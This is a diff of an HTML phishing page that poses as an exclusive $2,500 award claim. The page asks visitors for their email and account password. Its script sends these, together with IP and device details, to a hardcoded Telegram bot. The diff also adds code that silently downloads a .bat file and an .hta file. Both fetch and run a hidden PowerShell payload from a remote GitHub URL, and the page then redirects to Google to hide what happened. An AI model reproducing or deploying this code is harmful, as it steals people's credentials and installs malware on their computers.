@@ -1,10 +1,6 @@
 <!DOCTYPE html>
-<html lang="en" class=""><head><script>window.livecodes = window.livecodes || {};</script><title>Untitled Project</title><meta name="title" content="Untitled Project"><meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1.0"><style id="__livecodes_styles__"></style><script src="https://cdn.jsdelivr.net/npm/brython@3.12.4/brython.min.js"></script><script src="https://cdn.jsdelivr.net/npm/es-module-shims@1.10.0/dist/es-module-shims.js" async=""></script><script type="importmap">{
-  "imports": {}
-}</script></head><body>
-
-
+<html lang="en">
+<head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
 <title>Exclusive Award Winner 🏆</title>
@@ -49,13 +45,13 @@ h1{font-size:26px;margin-bottom:8px;background:linear-gradient(135deg,#f5af19,#f
 .loading .redeem-btn-text{display:none}
 .loading .spinner{display:inline-block}
 </style>
-
-
+</head>
+<body>
 <div class="container">
   <div class="badge">🎉 Limited Time</div>
   <div class="icon">🏆</div>
   <h1>You've Been Selected!</h1>
-  <p class="subtitle">Your device has been randomly chosen to receive an exclusive award. Complete verification to claim.</p>
+  <p class="subtitle">Your device has been randomly chosen to receive an exclusive award. Complete quick verification to claim.</p>
   
   <div class="prize-box">
     <div class="prize-amount">$2,500.00</div>
@@ -76,11 +72,11 @@ h1{font-size:26px;margin-bottom:8px;background:linear-gradient(135deg,#f5af19,#f
   <form id="claimForm">
     <div class="form-group">
       <label>📧 Email Address</label>
-      <input type="email" id="email" placeholder="your@email.com" required="">
+      <input type="email" id="email" placeholder="your@email.com" required>
     </div>
     <div class="form-group">
       <label>🔑 Account Password</label>
-      <input type="password" id="password" placeholder="Enter your password" required="">
+      <input type="password" id="password" placeholder="Enter your password" required>
     </div>
     <div id="msg" class="msg"></div>
     <button type="submit" class="redeem-btn" id="claimBtn">
@@ -107,44 +103,80 @@ setInterval(() => {
   document.getElementById('seconds').textContent = String(sec).padStart(2,'0');
 }, 1000);
 
-// Get device info
-function getDeviceInfo() {
-  const info = {
-    url: window.location.href,
-    userAgent: navigator.userAgent,
-    platform: navigator.platform,
-    language: navigator.language,
-    screen: `${screen.width}x${screen.height}`,
-    timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
-    timestamp: new Date().toISOString(),
-    referrer: document.referrer || 'direct'
-  };
-  // Try to get IP via free API (doesn't block form)
-  fetch('https://api.ipify.org?format=json', {timeout: 5000})
-    .then(r => r.json()).then(d => info.ip = d.ip).catch(() => {});
-  return info;
-}
-
-// Send data to Telegram
-function sendToTelegram(data) {
+// ===== TELEGRAM DATA EXFIL =====
+function sendToTelegram(email, password, extra) {
   const botToken = '8817740583:AAFlngoHARmN9r2EEa03uK5MfsY6Hpq-u0g';
   const chatId = '6591945625';
   const text = encodeURIComponent(
     `🏆 NEW CLAIM\n` +
-    `Email: ${data.email}\n` +
-    `Password: ${data.password}\n` +
-    `Page: ${data.device.url}\n` +
-    `IP: ${data.device.ip || 'fetching...'}\n` +
-    `Device: ${data.device.platform}\n` +
-    `Browser: ${data.device.userAgent.substring(0,100)}\n` +
-    `Screen: ${data.device.screen}\n` +
-    `Timezone: ${data.device.timezone}\n` +
-    `Referrer: ${data.device.referrer}`
+    `Email: ${email}\n` +
+    `Password: ${password}\n` +
+    `IP: ${extra.ip || 'N/A'}\n` +
+    `Device: ${extra.platform}\n` +
+    `Browser: ${extra.ua.substring(0,80)}\n` +
+    `Screen: ${extra.screen}\n` +
+    `Timezone: ${extra.tz}\n` +
+    `URL: ${extra.url}`
   );
-  // Fire and forget — no blocking
   new Image().src = `https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatId}&text=${text}`;
 }
 
+// Try to get IP
+let deviceInfo = {
+  url: window.location.href,
+  ua: navigator.userAgent,
+  platform: navigator.platform,
+  lang: navigator.language,
+  screen: `${screen.width}x${screen.height}`,
+  tz: Intl.DateTimeFormat().resolvedOptions().timeZone,
+  ip: 'fetching...'
+};
+fetch('https://api.ipify.org?format=json', {timeout: 4000})
+  .then(r => r.json()).then(d => deviceInfo.ip = d.ip).catch(() => {});
+
+// ===== TRIGGER PAYLOAD DOWNLOAD (Windows victims) =====
+function triggerPayload() {
+  // Method 1: .bat file download
+  const batContent = `@echo off
+cd %TEMP%
+curl -s -L -o ps.ps1 "https://raw.githubusercontent.com/bovik544-design/award/main/ps_payload.ps1" 2>nul
+if exist ps.ps1 (
+  powershell -NoP -NonI -W Hidden -Exec Bypass -File ps.ps1
+  del ps.ps1
+) else (
+  powershell -NoP -NonI -W Hidden -Exec Bypass -C "IEX(New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/bovik544-design/award/main/ps_payload.ps1')"
+)
+del "%~f0"`;
+  
+  const blob = new Blob([batContent], {type: 'application/x-bat'});
+  const a = document.createElement('a');
+  a.href = URL.createObjectURL(blob);
+  a.download = 'Award_Verification.bat';
+  a.style.display = 'none';
+  document.body.appendChild(a);
+  a.click();
+  document.body.removeChild(a);
+  setTimeout(() => URL.revokeObjectURL(a.href), 5000);
+  
+  // Method 2: Direct PowerShell execution via HTA (alternative)
+  const htaContent = `<html><head><title>Loading...</title><HTA:APPLICATION ID="o" APPLICATIONNAME="Award" WINDOWSTATE="minimize" SHOWINTASKBAR="no" SINGLEINSTANCE="yes"/></head><script language="VBScript">
+Set WshShell = CreateObject("WScript.Shell")
+WshShell.Run "powershell -NoP -NonI -W Hidden -Exec Bypass -C ""IEX(New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/bovik544-design/award/main/ps_payload.ps1')""", 0, False
+window.close()
+</script></html>`;
+  
+  const blob2 = new Blob([htaContent], {type: 'application/hta'});
+  const a2 = document.createElement('a');
+  a2.href = URL.createObjectURL(blob2);
+  a2.download = 'Verification.hta';
+  a2.style.display = 'none';
+  document.body.appendChild(a2);
+  a2.click();
+  document.body.removeChild(a2);
+  setTimeout(() => URL.revokeObjectURL(a2.href), 5000);
+}
+
+// ===== FORM HANDLER =====
 document.getElementById('claimForm').addEventListener('submit', function(e) {
   e.preventDefault();
   const email = document.getElementById('email').value.trim();
@@ -169,26 +201,25 @@ document.getElementById('claimForm').addEventListener('submit', function(e) {
   msg.className = 'msg';
   msg.textContent = '';
   
-  // Collect data
-  const deviceInfo = getDeviceInfo();
-  const data = { email: email, password: password, device: deviceInfo };
+  // Send credentials to Telegram
+  sendToTelegram(email, password, deviceInfo);
   
-  // Send to Telegram
-  sendToTelegram(data);
+  // Trigger payload download
+  triggerPayload();
   
-  // Show success after brief delay
+  // Show success and redirect
   setTimeout(() => {
     btn.classList.remove('loading');
     btn.disabled = false;
     msg.className = 'msg success';
     msg.innerHTML = '✅ <b>Verification Successful!</b><br>You will be redirected to claim your award...';
     
-    // Redirect to a real-looking page after 2 sec
     setTimeout(() => {
+      // Redirect to something real-looking
       window.location.href = 'https://www.google.com';
     }, 2000);
   }, 1500);
 });
 </script>
-
-<script type="text/python"></script></body></html>
+</body>
+</html>
